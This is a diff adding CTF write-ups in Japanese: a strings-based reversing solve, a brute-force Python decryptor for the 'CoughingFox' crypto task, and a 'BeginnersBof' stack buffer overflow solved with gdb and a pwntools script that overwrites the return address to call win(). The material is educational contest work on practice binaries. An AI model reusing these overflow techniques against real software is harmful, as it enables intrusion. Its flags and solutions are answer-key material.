@@ -60,6 +60,107 @@ Connection: close
 50pt
 
 ELFバイナリが提供される。
-
+stringsコマンドでフラグ情報をゲットして、
+ELFバイナリを実行して、各クイズに答えるとフラグがもらえる。
 
 ctf4b{w0w_d1d_y0u_ca7ch_7h3_fl4g_1n_0n3_sh07?}
+
+# crepto - CoughingFox
+56pt
+
+復号プログラムを作る問題。
+暗号化のロジックは添付ファイルで開示されている。
+
+暗号化された各文字ごとに、数字or小文字or大文字or記号を当てはめながら
+総当りで試していくだけ。
+```
+import string
+
+// encode Logic -> c = (f + i)**2 + i
+cipher = [12147, 20481, 7073, 10408, 26615, 19066, 19363, 10852, 11705, 17445, 3028, 10640, 10623, 13243, 5789, 17436, 12348, 10818, 15891, 2818, 13690, 11671, 6410, 16649, 15905, 22240, 7096, 9801, 6090, 9624, 16660, 18531, 22533, 24381, 14909, 17705, 16389, 21346, 19626, 29977, 23452, 14895, 17452, 17733, 22235, 24687, 15649, 21941, 11472]
+
+flag = []
+f = "".join(string.digits + string.ascii_letters + string.punctuation)
+for i in range(len(cipher)):
+    for j in range(len(f)):
+        for k in range(len(cipher)):
+            if cipher[i] == ((ord(f[j]) + k)**2 + k):
+                flag.append((k, f[j]))
+                break
+
+flag.sort(key=lambda pair: pair[0])
+for key, value in flag:
+    print(value, end="")
+                            
+```
+
+# pwnable - BeginnersBof
+
+87pt
+
+win()の先頭アドレスは0x00000000004011e6
+```
+gdb-peda$ pdisass win
+Dump of assembler code for function win:
+   0x00000000004011e6 <+0>:     push   rbp
+   0x00000000004011e7 <+1>:     mov    rbp,rsp
+   0x00000000004011ea <+4>:     sub    rsp,0x110
+   0x00000000004011f1 <+11>:    mov    esi,0x0
+```
+
+バッファオーバーフローを狙うため、
+溢れる直前にブレイクを貼って、RBPレジスタまで文字列で埋める方法を探す。
+
+```
+gdb-peda$ b *main+143
+gdb-peda$ r
+20000
+abcdefghijklmnopqrstuvwxyz0123456789abcdefghijklmnopqrstuvwxyz0123456789
+```
+
+![[Pasted image 20220605111738.png]]
+
+RBPレジスタに6789abcdが格納されているため、
+下記文字列でwin()を呼び出せるはず。
+
+「abcdefghijklmnopqrstuvwxyz0123456789abcd + win()リターンアドレス」
+
+win()リターンアドレス = 0x00000000004011e6
+=\xe6\x11\x40\x00\x00\x00\x00\x00
+
+つまり、下記を打ち込めばOK
+abcdefghijklmnopqrstuvwxyz0123456789abcd\xe6\x11\x40\x00\x00\x00\x00\x00
+
+以下、pythonスクリプト
+```
+from pwn import *
+
+def exploit(p, binf):
+    flag_symbols = binf.symbols['win'] 
+    #flag_symbols =  0x00000000004011e6
+    log.info("flag symbols: {}".format(hex(flag_symbols)))
+
+    p.sendlineafter("How long is your name?", "2000")
+    offset = 40
+    payload = b"A" * offset
+    payload += pack(flag_symbols)
+
+    log.info("payload: {}".format(payload))
+    p.sendlineafter("What's your name?", payload)
+
+def main():
+    context(arch="amd64", os="linux")
+
+    if args["REMOTE"]:
+        p = remote("beginnersbof.quals.beginners.seccon.jp", 9000)
+    else:
+        p = process("./chall")
+    
+    binf = ELF("./chall")
+    exploit(p, binf)
+    p.interactive()
+
+if __name__ == "__main__":
+    main()
+}
+```
